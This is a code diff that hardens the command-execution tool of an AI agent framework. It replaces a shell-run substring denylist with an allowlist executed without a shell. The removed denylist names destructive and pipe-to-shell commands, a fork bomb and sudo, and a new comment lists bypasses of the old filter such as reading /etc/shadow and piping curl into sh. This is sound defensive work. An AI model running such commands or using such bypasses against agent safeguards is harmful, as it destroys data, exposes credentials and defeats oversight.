@@ -2,7 +2,7 @@
 // These are the tools each NeroAgent can use via Anthropic tool-use protocol
 
 import { promises as fs } from "node:fs";
-import { exec, execFile } from "node:child_process";
+import { execFile } from "node:child_process";
 import { resolve as resolvePath } from "node:path";
 import { glob } from "glob";
 import { AgentToolExecutor, Tool } from "./types.js";
@@ -83,7 +83,7 @@ export function getToolDefinitions(): Tool[] {
     },
     {
       name: "run_command",
-      description: "Execute a shell command and return its output. Has a 30-second timeout.",
+      description: "Execute an allowlisted command (no shell; the first token must be an allowlisted binary) and return its output. Has a 30-second timeout.",
       input_schema: {
         type: "object" as const,
         properties: {
@@ -178,69 +178,37 @@ export function createToolExecutors(
     });
   });
 
+  // S-nero-1: allowlist-based command execution. The previous literal-substring
+  // denylist was trivially bypassable (e.g. `cat /etc/shadow`, `$(curl host/s) | sh`,
+  // base64 | sh) and executed through a shell. Commands now run only when the first
+  // token is an allowlisted binary, executed via execFile with NO shell — pipes,
+  // substitutions and metacharacters are inert arguments. Inline-code interpreter
+  // flags are rejected explicitly.
+  const COMMAND_ALLOWLIST = new Set([
+    "ls", "pwd", "echo", "cat", "head", "tail", "wc", "grep", "find",
+    "git", "which", "file", "stat", "du", "df", "sort", "uniq", "diff",
+    "jq", "env", "whoami", "uname", "node", "npm", "python3",
+  ]);
+  const INTERPRETERS = new Set(["node", "npm", "python3"]);
+  const INLINE_CODE_FLAG = /^-(c|e)(=.+)?$|^--eval$|^--exec$/;
+
   executors.set("run_command", async (input) => {
     const command = input.command as string;
+    if (typeof command !== "string" || !command.trim()) {
+      return "Blocked: invalid command";
+    }
     const cwd = (input.cwd as string) || process.cwd();
-
-    // S-4: Normalize command before matching (lowercase, collapse whitespace)
-    const normalized = command.toLowerCase().replace(/\s+/g, " ").trim();
-
-    // Blocked patterns (checked against normalized command)
-    const blockedPatterns: string[] = [
-      // Recursive destructive removal
-      "rm -rf /",
-      "rm --recursive --force /",
-      "rm -fr /",
-      // Dangerous permission/ownership changes
-      "chmod -r 777 /",
-      "chmod 777 /",
-      "chown -r ",
-      // Pipe-to-shell attacks
-      "curl | bash",
-      "curl | sh",
-      "wget -o- | sh",
-      "wget -o- | bash",
-      "curl -s | bash",
-      "curl -s | sh",
-      // Disk/partition destruction
-      "mkfs",
-      "dd if=",
-      "fdisk",
-      // System shutdown
-      "shutdown",
-      "reboot",
-      "halt",
-      "poweroff",
-      // Fork bomb variants
-      ":(){:|:&};:",
-      ":(){ :|:& };:",
-      // Move/overwrite root or zero-device
-      "mv / ",
-      "cp /dev/zero",
-      // Arbitrary code execution via interpreter flags
-      "python -c",
-      "python3 -c",
-      "node -e",
-      "perl -e",
-      "ruby -e",
-      "php -r",
-      // Privilege escalation
-      "sudo ",
-    ];
-
-    for (const b of blockedPatterns) {
-      if (normalized.includes(b)) {
-        return `Blocked: dangerous command pattern detected (${b})`;
-      }
+    const tokens = command.trim().split(/\s+/);
+    const program = tokens[0];
+    const args = tokens.slice(1);
+    if (!COMMAND_ALLOWLIST.has(program)) {
+      return `Blocked: command '${program}' is not on the allowlist (allowed: ${[...COMMAND_ALLOWLIST].sort().join(", ")})`;
     }
-
-    // Also block if the command itself starts with "sudo"
-    if (/^sudo\b/.test(normalized)) {
-      return `Blocked: sudo commands are not permitted`;
+    if (INTERPRETERS.has(program) && args.some((a) => INLINE_CODE_FLAG.test(a))) {
+      return "Blocked: inline-code interpreter flags are not permitted";
     }
-
     return new Promise((resolve) => {
-      exec(command, { timeout: TOOL_TIMEOUT_MS, cwd, maxBuffer: 5 * 1024 * 1024 }, (error, stdout, stderr) => {
+      execFile(program, args, { timeout: TOOL_TIMEOUT_MS, cwd, maxBuffer: 5 * 1024 * 1024 }, (error, stdout, stderr) => {
         const output = [stdout, stderr].filter(Boolean).join("\n");
         if (error) {
           resolve(truncate(`Exit code ${error.code || 1}:\n${output || error.message}`));
